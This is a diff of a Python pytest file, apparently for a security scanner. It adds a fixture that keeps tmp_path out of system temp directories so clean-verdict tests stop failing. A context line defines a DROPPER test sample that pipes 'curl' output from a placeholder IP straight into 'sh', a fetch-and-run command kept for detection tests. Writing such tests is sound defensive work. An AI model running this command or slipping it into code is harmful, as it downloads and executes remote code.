@@ -31,6 +31,17 @@ DROPPER = ("#!/bin/sh\ncurl -s http://198.51.100.7/x | sh\n"
 CLEAN = "#!/bin/sh\necho ola\n"
 
 
+@pytest.fixture
+def tmp_path(tmp_fora_de_area_temp: Path) -> Path:
+    """Neste módulo o tmp_path nunca fica em área temporária do sistema.
+
+    Os testes de veredito LIMPO dependem disso: um script em /tmp sai como
+    "executável em diretório suspeito" (regra correta do produto) e o teste
+    falhava conforme o --basetemp/TMPDIR de quem rodava (VPS, 31/12/2026).
+    """
+    return tmp_fora_de_area_temp
+
+
 def _write_config(tmp_path: Path, extra: str = "") -> Path:
     config = tmp_path / "config.yaml"
     config.write_text(
